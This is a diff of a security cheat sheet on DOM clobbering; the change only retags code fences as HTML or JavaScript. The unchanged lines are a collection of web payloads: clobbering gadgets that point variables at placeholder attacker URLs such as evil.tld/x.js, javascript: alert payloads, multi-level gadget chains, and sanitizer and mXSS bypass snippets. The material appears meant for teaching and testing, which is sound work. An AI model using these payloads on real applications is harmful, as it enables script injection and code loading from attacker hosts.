@@ -40,25 +40,25 @@ DOM clobbering uses injected HTML names or IDs to influence properties exposed b
 <summary>Core Mechanics: Named Access</summary>
 
 {% code title="Named access applies to id on ANY element, and name on a fixed set (form, img, embed, object, iframe, etc.). This is spec behaviour, not a bug." overflow="wrap" %}
-```text
+```html
 <a id=x href="https://evil.tld"></a>  →  x  ===  window.x  ===  the <a> element
 ```
 {% endcode %}
 
 {% code title="Form controls (input, select, textarea, button) are exposed on the form by their name/id via the form.elements named getter." overflow="wrap" %}
-```text
+```html
 <form id=config><input name=apiUrl value="//evil.tld"></form>  →  config.apiUrl.value
 ```
 {% endcode %}
 
 {% code title="document named access is narrower than window&#x27;s but still covers img, form, embed, object, and named iframes." overflow="wrap" %}
-```text
+```html
 <img name=getElementById>  →  document.getElementById is now the <img>, not the function
 ```
 {% endcode %}
 
 {% code title="This collection trick is the backbone of multi-level gadget chains — see the chaining category." overflow="wrap" %}
-```text
+```html
 <a id=x></a><a id=x name=y href="javascript:alert(1)"></a>  →  x is an HTMLCollection; x.y is the 2nd anchor
 ```
 {% endcode %}
@@ -70,7 +70,7 @@ DOM clobbering uses injected HTML names or IDs to influence properties exposed b
 {% endcode %}
 
 {% code title="DOM clobbering only matters when script injection is blocked but HTML injection is allowed (e.g. behind a strict CSP or a sanitizer that strips &lt;script&gt;)." overflow="wrap" %}
-```text
+```javascript
 var x = window.x || {};  →  becomes the clobbered element when x is undefined
 ```
 {% endcode %}
@@ -82,25 +82,25 @@ var x = window.x || {};  →  becomes the clobbered element when x is undefined
 <summary>Value-Coercion Gadgets (turning nodes into strings/URLs)</summary>
 
 {% code title="&lt;a&gt; and &lt;area&gt; are the go-to elements when the sink expects a URL string." overflow="wrap" %}
-```text
+```html
 <a id=cdnUrl href="https://evil.tld/x.js"></a>  →  String(cdnUrl) === 'https://evil.tld/x.js'
 ```
 {% endcode %}
 
 {% code title="Modern CSP often allows javascript: navigations only when &#x27;unsafe-inline&#x27;/no navigate-to is set; test the sink before relying on it." overflow="wrap" %}
-```text
+```html
 <a id=cfg href="javascript:alert(document.domain)"></a>  →  location = cfg.href / x.src = cfg
 ```
 {% endcode %}
 
 {% code title="Prefer &lt;input value=...&gt; for a clean string; &lt;output&gt;&#x27;s value reflects text content." overflow="wrap" %}
-```text
+```html
 <form id=token><output name=value>SECRET_OVERRIDE</output></form>  →  token.value coerces via the form named getter
 ```
 {% endcode %}
 
 {% code title="HTMLCollection also has .item() and .namedItem() — both can be clobbered or used for indexing." overflow="wrap" %}
-```text
+```html
 <a id=length href=#></a><a id=length></a>  →  length becomes an HTMLCollection (length property = 2)
 ```
 {% endcode %}
@@ -112,7 +112,7 @@ var x = window.x || {};  →  becomes the clobbered element when x is undefined
 {% endcode %}
 
 {% code title="Cross-origin srcdoc/script restrictions apply; same-origin srcdoc is the powerful case." overflow="wrap" %}
-```text
+```html
 <iframe name=self srcdoc="<script>top.x=1</script>"></iframe>  →  window.self / named frame access
 ```
 {% endcode %}
@@ -124,31 +124,31 @@ var x = window.x || {};  →  becomes the clobbered element when x is undefined
 <summary>Multi-Level Gadget Chains (a.b.c)</summary>
 
 {% code title="Nesting actual &lt;form&gt; elements is invalid HTML and sanitizers may flatten it; the HTMLCollection technique avoids real nesting." overflow="wrap" %}
-```text
+```html
 <form id=a><form id=a name=b><input id=b name=c value=PWN></form></form>  →  a.b.c.value
 ```
 {% endcode %}
 
 {% code title="Works for window.x.y, document.x.y where named access bridges each hop." overflow="wrap" %}
-```text
+```html
 <a id=x><a id=x name=y href="https://evil.tld"></a>  →  x.y === the 2nd anchor; x.y reachable as a 2-level chain
 ```
 {% endcode %}
 
 {% code title="Test the exact element/name interplay in DevTools — collection ordering and named getters differ subtly across browsers." overflow="wrap" %}
-```text
+```html
 <form id=cfg><input name=a><form name=a><input name=b value=...></form></form> (collection on cfg.a → cfg.a.b)
 ```
 {% endcode %}
 
 {% code title="DOM-walking sanitizers historically broke when childNodes/nextSibling/attributes were clobbered — see sanitizer bypass." overflow="wrap" %}
-```text
+```html
 <input id=x><input id=x name=attributes>  →  x.attributes clobbers the NamedNodeMap accessor
 ```
 {% endcode %}
 
 {% code title="DOM clobbering and prototype pollution are often confused — they compose well but are distinct primitives." overflow="wrap" %}
-```text
+```javascript
 window.__proto__  is NOT clobberable, but window.foo.bar where foo is undefined IS
 ```
 {% endcode %}
@@ -160,7 +160,7 @@ window.__proto__  is NOT clobberable, but window.foo.bar where foo is undefined 
 <summary>Sanitizer &amp; Filter Bypass</summary>
 
 {% code title="This is the core reason DOM clobbering matters: it survives sanitizers built to stop XSS." overflow="wrap" %}
-```text
+```html
 <a id=defaultAvatar href="//evil.tld/x"></a>  (no <script>, no on* handlers)
 ```
 {% endcode %}
@@ -172,13 +172,13 @@ DOMPurify default config ALLOWS id and name  →  clobbering passes unless SANIT
 {% endcode %}
 
 {% code title="mXSS and clobbering are complementary — mutation gets nodes past the filter, clobbering weaponises the benign survivors." overflow="wrap" %}
-```text
+```html
 <form><math><mtext></form><form><mglyph><style></math><img src=x onerror=...> (mutation/mXSS to smuggle nodes)
 ```
 {% endcode %}
 
 {% code title="template.content is a DocumentFragment; named access on the template id still works." overflow="wrap" %}
-```text
+```html
 <template id=x><script>...</script></template>  →  inert content survives some sanitizers
 ```
 {% endcode %}
